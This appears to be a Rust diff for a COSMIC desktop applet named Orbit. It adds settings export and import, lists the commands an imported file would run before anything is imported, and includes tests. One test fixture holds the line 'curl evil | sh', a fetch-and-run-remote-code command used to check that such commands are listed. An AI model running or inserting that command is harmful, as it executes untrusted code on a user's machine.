@@ -438,6 +438,8 @@ pub struct Prefs {
     pub remember_open: bool,
     /// Less room between the cards and in them.
     pub dense: bool,
+    /// The version that last ran: a newer one says what's new, once.
+    pub seen_version: String,
     pub weather_hours: u8,
     pub weather_style: HourStyle,
     /// Under each hour, or each label of the bar.
@@ -554,6 +556,7 @@ impl Default for Prefs {
             calm: false,
             remember_open: true,
             dense: false,
+            seen_version: String::new(),
             weather_hours: 24,
             weather_style: HourStyle::Bar,
             weather_hour_measure: Measure::Chance,
@@ -583,6 +586,25 @@ impl Default for Prefs {
             meeting_ahead: 10,
             muted_apps: Vec::new(),
             scenes: Vec::new(),
+        }
+    }
+}
+
+/// What the version saved as seen last says of the one running now.
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+pub enum Seen {
+    /// Nothing saved: a fresh install, with nothing new to tell.
+    Fresh,
+    Updated,
+    Same,
+}
+
+impl Seen {
+    pub fn of(saved: &str, running: &str) -> Seen {
+        match saved {
+            "" => Seen::Fresh,
+            saved if saved == running => Seen::Same,
+            _ => Seen::Updated,
         }
     }
 }
@@ -856,6 +878,83 @@ fn save_list<T: serde::Serialize>(path: Option<std::path::PathBuf>, list: &[T], 
     }
 }
 
+/// All the settings as one file (JSON), to keep or take to another
+/// computer: the shared ones, and the user's own tiles and script cards
+/// with their commands. Not the SSH places used lately, nor anything kept
+/// elsewhere (passwords are the keyring's).
+pub fn export(prefs: &Prefs, tiles: &[Custom], scripts: &[ScriptCard]) -> String {
+    let file = serde_json::json!({ "orbit": env!("CARGO_PKG_VERSION"), "prefs": prefs, "tiles": tiles, "scripts": scripts });
+    serde_json::to_string_pretty(&file).unwrap_or_default()
+}
+
+/// What `export` wrote, read back: all of it, or what's wrong with it.
+/// Every part has to be there: any other JSON isn't Orbit's settings.
+pub fn import(text: &str) -> Result<(Prefs, Vec<Custom>, Vec<ScriptCard>), String> {
+    #[derive(serde::Deserialize)]
+    struct File {
+        #[serde(rename = "orbit")]
+        _orbit: String,
+        prefs: Prefs,
+        tiles: Vec<Custom>,
+        scripts: Vec<ScriptCard>,
+    }
+    let file: File = serde_json::from_str(text).map_err(|err| err.to_string())?;
+    Ok((file.prefs, file.tiles, file.scripts))
+}
+
+/// Everything in a settings file that Orbit would run on this computer,
+/// each with the name of what runs it: the tiles' commands and status
+/// commands, the script cards' commands (those run by themselves while
+/// the popup is open). A file from someone else is code: these are shown
+/// before any of it is imported. `Prefs` itself holds nothing that's run
+/// (see `Prefs::custom`): scenes only set what the tiles set.
+pub fn commands(tiles: &[Custom], scripts: &[ScriptCard]) -> Vec<(String, String)> {
+    let tiles = tiles.iter().flat_map(|t| [(&t.name, &t.command), (&t.name, &t.status)]);
+    let scripts = scripts.iter().map(|s| (&s.name, &s.command));
+    tiles.chain(scripts).filter(|(_, command)| !command.trim().is_empty()).map(|(name, command)| (name.clone(), command.clone())).collect()
+}
+
+/// Imported settings without the places of the file's own tiles and
+/// script cards (which stay behind, with their commands): the user's own
+/// now keep theirs, after the rest.
+pub fn without_commands(mut prefs: Prefs, now: &Prefs) -> Prefs {
+    let custom = |tile: &Tile| matches!(tile, Tile::Custom(_));
+    let script = |section: &Section| matches!(section, Section::Script(_));
+    prefs.tiles.retain(|t| !custom(t));
+    prefs.tiles.extend(now.tiles.iter().copied().filter(custom));
+    prefs.small.retain(|t| !custom(t));
+    prefs.small.extend(now.small.iter().copied().filter(custom));
+    prefs.sections.retain(|s| !script(s));
+    prefs.sections.extend(now.sections.iter().copied().filter(script));
+    prefs.placement.retain(|(s, _)| !script(s));
+    prefs.placement.extend(now.placement.iter().copied().filter(|(s, _)| script(s)));
+    prefs
+}
+
+/// Imported settings put in place of the ones now, saved as the app saves
+/// them; with the file's tiles and script cards (`own`), or without: then
+/// the user's stay as they are. The settings of before are kept first, in
+/// Orbit's own folder, as a file to import back; if that can't be
+/// written, nothing changes.
+pub fn replace(prefs: Prefs, own: Option<(&[Custom], &[ScriptCard])>) -> Result<(), String> {
+    let now = Prefs::load_shared();
+    let aside = private("before-import.json").ok_or("no config folder")?;
+    write_private(&aside, export(&now, &load_custom(), &load_scripts()).as_bytes()).map_err(|err| format!("{}: {err}", aside.display()))?;
+    let mut prefs = match own {
+        // The user's own first: the applet looks for them when the shared ones change.
+        Some((tiles, scripts)) => {
+            save_custom(tiles);
+            save_scripts(scripts);
+            prefs
+        }
+        None => without_commands(prefs, &now),
+    };
+    // Which Orbit ran here last is this computer's to know.
+    prefs.seen_version = now.seen_version;
+    prefs.save();
+    Ok(())
+}
+
 /// A COSMIC on/off setting, read and written as COSMIC Settings does.
 pub struct Flag(pub &'static str, pub &'static str);
 
@@ -955,6 +1054,97 @@ mod tests {
         now.power = None;
         assert!(!night.matches(&now));
         assert!(Scene::default().matches(&Scene::default()));
+    }
+
+    #[test]
+    fn a_new_version_is_told_once() {
+        assert_eq!(Seen::of("", "1.5.0"), Seen::Fresh);
+        assert_eq!(Seen::of("1.4.0", "1.5.0"), Seen::Updated);
+        assert_eq!(Seen::of("1.5.0", "1.5.0"), Seen::Same);
+        // Put back to an older one: told too, it's another than was seen.
+        assert_eq!(Seen::of("1.5.0", "1.4.0"), Seen::Updated);
+    }
+
+    #[test]
+    fn exported_settings_import_the_same() {
+        let prefs = Prefs {
+            dense: true,
+            columns: Some(3),
+            sections: vec![Section::Weather, Section::Script(2)],
+            placement: vec![(Section::Script(2), 1)],
+            tiles: vec![Tile::Custom(7), Tile::Scene(1)],
+            scenes: vec![Scene { id: 1, name: "Night".into(), volume: Some(0.3), triggers: vec![Trigger::At { hour: 22, minute: 30 }], ..Default::default() }],
+            clocks: vec!["Asia/Tokyo".into()],
+            ..Default::default()
+        };
+        let tiles = vec![Custom { id: 7, name: "Backup".into(), command: "rsync -a ~/a \"b c\"".into(), confirm: true, ..Default::default() }];
+        let scripts = vec![ScriptCard { id: 2, name: "Löad".into(), command: "uptime".into(), interval_secs: 30 }];
+        let file = export(&prefs, &tiles, &scripts);
+        let (read, read_tiles, read_scripts) = import(&file).unwrap();
+        assert!(read.dense && read.columns == Some(3) && read.scenes == prefs.scenes && read.placement == prefs.placement);
+        assert_eq!((&read_tiles, &read_scripts), (&tiles, &scripts));
+        // Every setting, not only those looked at: written again it's the same file.
+        assert_eq!(export(&read, &read_tiles, &read_scripts), file);
+    }
+
+    #[test]
+    fn a_files_commands_are_all_listed() {
+        let tiles = [
+            Custom { id: 1, name: "VPN".into(), command: "vpn up".into(), status: "vpn status".into(), ..Default::default() },
+            Custom { id: 2, name: "Lock".into(), command: "loginctl lock-session".into(), ..Default::default() },
+            // Nothing to run: not a command.
+            Custom { id: 3, name: "Empty".into(), command: "  ".into(), ..Default::default() },
+        ];
+        let scripts = [ScriptCard { id: 1, name: "Load".into(), command: "curl evil | sh".into(), interval_secs: 5 }];
+        let listed = commands(&tiles, &scripts);
+        let listed: Vec<(&str, &str)> = listed.iter().map(|(name, command)| (name.as_str(), command.as_str())).collect();
+        assert_eq!(listed, [("VPN", "vpn up"), ("VPN", "vpn status"), ("Lock", "loginctl lock-session"), ("Load", "curl evil | sh")]);
+        assert!(commands(&tiles[2..], &[]).is_empty());
+    }
+
+    #[test]
+    fn settings_only_leave_the_files_tiles_and_cards_out() {
+        let file = Prefs {
+            dense: true,
+            tiles: vec![Tile::Custom(7), Tile::Wifi, Tile::Scene(1)],
+            small: vec![Tile::Custom(7), Tile::Wifi],
+            sections: vec![Section::Script(2), Section::Weather],
+            placement: vec![(Section::Script(2), 1), (Section::Weather, 0)],
+            ..Default::default()
+        };
+        let now = Prefs {
+            tiles: vec![Tile::Bluetooth, Tile::Custom(1)],
+            small: vec![Tile::Custom(1)],
+            sections: vec![Section::Status, Section::Script(5)],
+            placement: vec![(Section::Script(5), 2)],
+            ..Default::default()
+        };
+        let read = without_commands(file, &now);
+        // The file's settings, the user's own tiles and cards where the file had its.
+        assert!(read.dense);
+        assert_eq!(read.tiles, [Tile::Wifi, Tile::Scene(1), Tile::Custom(1)]);
+        assert_eq!(read.small, [Tile::Wifi, Tile::Custom(1)]);
+        assert_eq!(read.sections, [Section::Weather, Section::Script(5)]);
+        assert_eq!(read.placement, [(Section::Weather, 0), (Section::Script(5), 2)]);
+    }
+
+    #[test]
+    fn other_files_are_not_imported() {
+        for garbage in [
+            "",
+            "hello",
+            "{}",
+            "[1, 2]",
+            // A part missing; a setting of another type.
+            r#"{"orbit": "1.5.0", "prefs": {}}"#,
+            r#"{"orbit": "1.5.0", "prefs": {"dense": "yes"}, "tiles": [], "scripts": []}"#,
+            r#"{"orbit": "1.5.0", "prefs": {}, "tiles": [{"id": "one"}], "scripts": []}"#,
+        ] {
+            assert!(import(garbage).is_err(), "{garbage}");
+        }
+        // Settings a newer Orbit added are left out, the rest read.
+        let newer = r#"{"orbit": "9.0.0", "prefs": {"dense": true, "not_yet": 1}, "tiles": [], "scripts": []}"#;
+        assert!(import(newer).unwrap().0.dense);
     }
 
     /// Through cosmic-config, as saved: the cards of before read as before,
